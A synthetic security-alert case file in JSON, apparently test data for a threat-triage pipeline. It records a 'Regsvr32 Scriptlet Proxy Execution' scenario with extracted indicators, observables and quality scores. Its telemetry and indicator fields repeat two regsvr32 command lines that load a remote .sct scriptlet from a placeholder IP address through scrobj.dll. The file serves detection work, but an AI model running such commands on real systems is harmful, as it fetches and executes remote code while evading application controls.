@@ -1,0 +1,458 @@
+{
+  "case_id": "syn_03_regsvr32_squiblydoo",
+  "st1": {
+    "ticket_id": "1d749b9c-528c-57d3-97ae-54d3fb3fbca3",
+    "ingestion_source": "alert_replay",
+    "created_at": "2026-12-06T07:03:42.647050Z",
+    "telemetry": {
+      "url": null,
+      "domain": null,
+      "page_title": "Regsvr32 Scriptlet Proxy Execution",
+      "page_context": "Inert synthetic scenario: regsvr32.exe loading remote scriptlet via scrobj.dll.\nSysmon process_creation observed Image = \"C:\\Windows\\System32\\regsvr32.exe\" and CommandLine = \"regsvr32.exe /s /n /u /i:http://198.51.100.55/calc.sct scrobj.dll\"\nSysmon process_creation observed Image = \"C:\\Windows\\SysWOW64\\regsvr32.exe\" and CommandLine = \"regsvr32.exe /s /u /i:https://198.51.100.55/init.sct scrobj.dll\"",
+      "referrer": null,
+      "user_agent": null
+    },
+    "iocs": [
+      {
+        "type": "url",
+        "value": "http://198.51.100.55/calc.sct",
+        "extraction_source": "raw_text",
+        "confidence": 1.0,
+        "tags": []
+      },
+      {
+        "type": "url",
+        "value": "https://198.51.100.55/init.sct",
+        "extraction_source": "raw_text",
+        "confidence": 1.0,
+        "tags": []
+      },
+      {
+        "type": "other",
+        "value": "C:\\Windows\\System32\\regsvr32.exe",
+        "extraction_source": "raw_text",
+        "confidence": 1.0,
+        "tags": []
+      },
+      {
+        "type": "other",
+        "value": "C:\\Windows\\SysWOW64\\regsvr32.exe",
+        "extraction_source": "raw_text",
+        "confidence": 1.0,
+        "tags": []
+      },
+      {
+        "type": "other",
+        "value": "regsvr32.exe /s /n /u /i:http://198.51.100.55/calc.sct scrobj.dll",
+        "extraction_source": "raw_text",
+        "confidence": 0.95,
+        "tags": []
+      },
+      {
+        "type": "other",
+        "value": "regsvr32.exe /s /u /i:https://198.51.100.55/init.sct scrobj.dll",
+        "extraction_source": "raw_text",
+        "confidence": 0.95,
+        "tags": []
+      },
+      {
+        "type": "other",
+        "value": "regsvr32.exe",
+        "extraction_source": "raw_text",
+        "confidence": 1.0,
+        "tags": [
+          "strict_file_extension"
+        ]
+      },
+      {
+        "type": "other",
+        "value": "scrobj.dll",
+        "extraction_source": "raw_text",
+        "confidence": 1.0,
+        "tags": [
+          "strict_file_extension"
+        ]
+      }
+    ],
+    "cti_matches": [],
+    "mitre_mapping": [],
+    "evidence_scores": {},
+    "llm_claims": [],
+    "verification_results": [],
+    "graph_reasoning_score": null,
+    "reasoning_paths": [],
+    "final_confidence": null,
+    "verdict": "unknown",
+    "severity": "info",
+    "generated_rules": [],
+    "recommendation": null,
+    "title": "Regsvr32 Scriptlet Proxy Execution",
+    "description": "Inert synthetic scenario: regsvr32.exe loading remote scriptlet via scrobj.dll.\nSysmon process_creation observed Image = \"C:\\Windows\\System32\\regsvr32.exe\" and CommandLine = \"regsvr32.exe /s /n /u /i:http://198.51.100.55/calc.sct scrobj.dll\"\nSysmon process_creation observed Image = \"C:\\Windows\\SysWOW64\\regsvr32.exe\" and CommandLine = \"regsvr32.exe /s /u /i:https://198.51.100.55/init.sct scrobj.dll\"",
+    "source_url": null,
+    "source_domain": null,
+    "analyst_note": "",
+    "captured_at": null,
+    "ingested_at": "2026-12-06T07:03:42.647050Z",
+    "observables": [
+      {
+        "type": "url",
+        "raw_value": "http://198.51.100.55/calc.sct",
+        "normalized_value": "http://198.51.100.55/calc.sct",
+        "extraction_source": "raw_text",
+        "char_span": [
+          200,
+          229
+        ],
+        "confidence": 1.0,
+        "validation_status": "valid",
+        "normalization_actions": [],
+        "network_scope": null,
+        "role": "INDICATOR",
+        "occurrences": [
+          {
+            "source": "raw_text",
+            "raw_value": "http://198.51.100.55/calc.sct",
+            "char_span": [
+              200,
+              229
+            ],
+            "confidence": 1.0
+          }
+        ],
+        "tags": []
+      },
+      {
+        "type": "url",
+        "raw_value": "https://198.51.100.55/init.sct",
+        "normalized_value": "https://198.51.100.55/init.sct",
+        "extraction_source": "raw_text",
+        "char_span": [
+          359,
+          389
+        ],
+        "confidence": 1.0,
+        "validation_status": "valid",
+        "normalization_actions": [],
+        "network_scope": null,
+        "role": "INDICATOR",
+        "occurrences": [
+          {
+            "source": "raw_text",
+            "raw_value": "https://198.51.100.55/init.sct",
+            "char_span": [
+              359,
+              389
+            ],
+            "confidence": 1.0
+          }
+        ],
+        "tags": []
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\regsvr32.exe",
+        "normalized_value": "C:\\Windows\\System32\\regsvr32.exe",
+        "extraction_source": "raw_text",
+        "char_span": [
+          122,
+          154
+        ],
+        "confidence": 1.0,
+        "validation_status": "valid",
+        "normalization_actions": [
+          "typed_context_extraction"
+        ],
+        "network_scope": null,
+        "role": "INDICATOR",
+        "occurrences": [
+          {
+            "source": "raw_text",
+            "raw_value": "C:\\Windows\\System32\\regsvr32.exe",
+            "char_span": [
+              122,
+              154
+            ],
+            "confidence": 1.0
+          }
+        ],
+        "tags": []
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\SysWOW64\\regsvr32.exe",
+        "normalized_value": "C:\\Windows\\SysWOW64\\regsvr32.exe",
+        "extraction_source": "raw_text",
+        "char_span": [
+          284,
+          316
+        ],
+        "confidence": 1.0,
+        "validation_status": "valid",
+        "normalization_actions": [
+          "typed_context_extraction"
+        ],
+        "network_scope": null,
+        "role": "INDICATOR",
+        "occurrences": [
+          {
+            "source": "raw_text",
+            "raw_value": "C:\\Windows\\SysWOW64\\regsvr32.exe",
+            "char_span": [
+              284,
+              316
+            ],
+            "confidence": 1.0
+          }
+        ],
+        "tags": []
+      },
+      {
+        "type": "command_line",
+        "raw_value": "regsvr32.exe /s /n /u /i:http://198.51.100.55/calc.sct scrobj.dll",
+        "normalized_value": "regsvr32.exe /s /n /u /i:http://198.51.100.55/calc.sct scrobj.dll",
+        "extraction_source": "raw_text",
+        "char_span": [
+          175,
+          240
+        ],
+        "confidence": 0.95,
+        "validation_status": "valid",
+        "normalization_actions": [
+          "typed_context_extraction"
+        ],
+        "network_scope": null,
+        "role": "INDICATOR",
+        "occurrences": [
+          {
+            "source": "raw_text",
+            "raw_value": "regsvr32.exe /s /n /u /i:http://198.51.100.55/calc.sct scrobj.dll",
+            "char_span": [
+              175,
+              240
+            ],
+            "confidence": 0.95
+          }
+        ],
+        "tags": []
+      },
+      {
+        "type": "command_line",
+        "raw_value": "regsvr32.exe /s /u /i:https://198.51.100.55/init.sct scrobj.dll",
+        "normalized_value": "regsvr32.exe /s /u /i:https://198.51.100.55/init.sct scrobj.dll",
+        "extraction_source": "raw_text",
+        "char_span": [
+          337,
+          400
+        ],
+        "confidence": 0.95,
+        "validation_status": "valid",
+        "normalization_actions": [
+          "typed_context_extraction"
+        ],
+        "network_scope": null,
+        "role": "INDICATOR",
+        "occurrences": [
+          {
+            "source": "raw_text",
+            "raw_value": "regsvr32.exe /s /u /i:https://198.51.100.55/init.sct scrobj.dll",
+            "char_span": [
+              337,
+              400
+            ],
+            "confidence": 0.95
+          }
+        ],
+        "tags": []
+      },
+      {
+        "type": "executable_name",
+        "raw_value": "regsvr32.exe",
+        "normalized_value": "regsvr32.exe",
+        "extraction_source": "raw_text",
+        "char_span": [
+          26,
+          38
+        ],
+        "confidence": 1.0,
+        "validation_status": "valid",
+        "normalization_actions": [
+          "typed_context_extraction"
+        ],
+        "network_scope": null,
+        "role": "INDICATOR",
+        "occurrences": [
+          {
+            "source": "raw_text",
+            "raw_value": "regsvr32.exe",
+            "char_span": [
+              26,
+              38
+            ],
+            "confidence": 1.0
+          },
+          {
+            "source": "raw_text",
+            "raw_value": "regsvr32.exe",
+            "char_span": [
+              175,
+              187
+            ],
+            "confidence": 1.0
+          },
+          {
+            "source": "raw_text",
+            "raw_value": "regsvr32.exe",
+            "char_span": [
+              337,
+              349
+            ],
+            "confidence": 1.0
+          }
+        ],
+        "tags": [
+          "strict_file_extension"
+        ]
+      },
+      {
+        "type": "executable_name",
+        "raw_value": "scrobj.dll",
+        "normalized_value": "scrobj.dll",
+        "extraction_source": "raw_text",
+        "char_span": [
+          68,
+          78
+        ],
+        "confidence": 1.0,
+        "validation_status": "valid",
+        "normalization_actions": [
+          "typed_context_extraction"
+        ],
+        "network_scope": null,
+        "role": "INDICATOR",
+        "occurrences": [
+          {
+            "source": "raw_text",
+            "raw_value": "scrobj.dll",
+            "char_span": [
+              68,
+              78
+            ],
+            "confidence": 1.0
+          },
+          {
+            "source": "raw_text",
+            "raw_value": "scrobj.dll",
+            "char_span": [
+              230,
+              240
+            ],
+            "confidence": 1.0
+          },
+          {
+            "source": "raw_text",
+            "raw_value": "scrobj.dll",
+            "char_span": [
+              390,
+              400
+            ],
+            "confidence": 1.0
+          }
+        ],
+        "tags": [
+          "strict_file_extension"
+        ]
+      }
+    ],
+    "quality": {
+      "status": "PASS",
+      "quality_score": 0.9175,
+      "completeness_score": 0.85,
+      "observable_validity_score": 1.0,
+      "content_signal_score": 1.0,
+      "provenance_completeness": 0.7,
+      "valid_observable_count": 8,
+      "invalid_observable_count": 0,
+      "duplicate_observable_count": 4,
+      "observable_candidates_truncated": 0,
+      "pre_extraction_truncation_count": 0,
+      "warnings": [],
+      "errors": [],
+      "rejected_observables": [],
+      "quality_gate_passed": true
+    },
+    "ingestion_provenance": {
+      "ingestion_source": "alert_replay",
+      "source_url": null,
+      "captured_at": null,
+      "ingested_at": "2026-12-06T07:03:42.647050Z",
+      "parser_version": "1.0",
+      "normalization_version": "1.0",
+      "raw_content_hash": "259c502b5055cbd502a3175eeee972ddb6ce153c1281cef77ba8d3a7b7a50db3",
+      "submitted_observable_count": 0,
+      "extracted_observable_count": 12,
+      "observable_candidates_total": 12,
+      "observable_candidates_processed": 12,
+      "observable_candidates_truncated": 0,
+      "raw_text_extraction_truncated": false,
+      "analyst_note_extraction_truncated": false,
+      "submitted_observables_truncated": 0,
+      "pre_extraction_truncation_count": 0
+    },
+    "normalization_metadata": {
+      "content_trust": "untrusted_external_text",
+      "config_hash": "4114635f40fd637f57afb9d22fef34f3604b905298c2c8c835bad944aca11463",
+      "duplicate_observables_collapsed": 4,
+      "rejected_observables_count": 0,
+      "refanged_observables_count": 0,
+      "normalized_observables_with_actions_count": 6,
+      "observable_candidates_total": 12,
+      "observable_candidates_processed": 12,
+      "observable_candidates_truncated": 0,
+      "raw_text_extraction_truncated": false,
+      "analyst_note_extraction_truncated": false,
+      "submitted_observables_truncated": 0,
+      "pre_extraction_truncation_count": 0
+    }
+  },
+  "st2_summary": {
+    "grounded_evidence": 0,
+    "grounded_entities": 0,
+    "grounded_attacks": 0
+  },
+  "retrieval_rrf_ids": [
+    "7d3f8baf-ceb3-55b5-ae23-ed46fdefad2c",
+    "50891117-583d-56d2-b6fb-a9ff70debbe7",
+    "a407c343-27f0-52c8-a3e8-46ebb6b057ce",
+    "c3ce22bb-0293-5e3b-b99a-b040354bdf25",
+    "fcec42c8-f23d-5716-85dd-2eac88cc256b",
+    "748ca8e7-6ebb-598e-8ace-054b9cad36d6",
+    "68be6e47-78eb-51ad-9f4d-b202f6a442a9",
+    "77108e2c-d274-5529-b926-213579f73220",
+    "3339170c-cbe5-52e4-9dd4-baa53a4fee86",
+    "112171c3-76e6-523c-a544-986c28b45f0d"
+  ],
+  "fusion_m2_ids": [
+    "7d3f8baf-ceb3-55b5-ae23-ed46fdefad2c",
+    "50891117-583d-56d2-b6fb-a9ff70debbe7",
+    "a407c343-27f0-52c8-a3e8-46ebb6b057ce",
+    "c3ce22bb-0293-5e3b-b99a-b040354bdf25",
+    "3339170c-cbe5-52e4-9dd4-baa53a4fee86",
+    "112171c3-76e6-523c-a544-986c28b45f0d",
+    "fcec42c8-f23d-5716-85dd-2eac88cc256b",
+    "748ca8e7-6ebb-598e-8ace-054b9cad36d6",
+    "68be6e47-78eb-51ad-9f4d-b202f6a442a9",
+    "77108e2c-d274-5529-b926-213579f73220"
+  ],
+  "fusion_m3_ids": [
+    "7d3f8baf-ceb3-55b5-ae23-ed46fdefad2c",
+    "50891117-583d-56d2-b6fb-a9ff70debbe7",
+    "a407c343-27f0-52c8-a3e8-46ebb6b057ce",
+    "c3ce22bb-0293-5e3b-b99a-b040354bdf25",
+    "3339170c-cbe5-52e4-9dd4-baa53a4fee86",
+    "112171c3-76e6-523c-a544-986c28b45f0d",
+    "fcec42c8-f23d-5716-85dd-2eac88cc256b",
+    "748ca8e7-6ebb-598e-8ace-054b9cad36d6",
+    "68be6e47-78eb-51ad-9f4d-b202f6a442a9",
+    "77108e2c-d274-5529-b926-213579f73220"
+  ]
+}
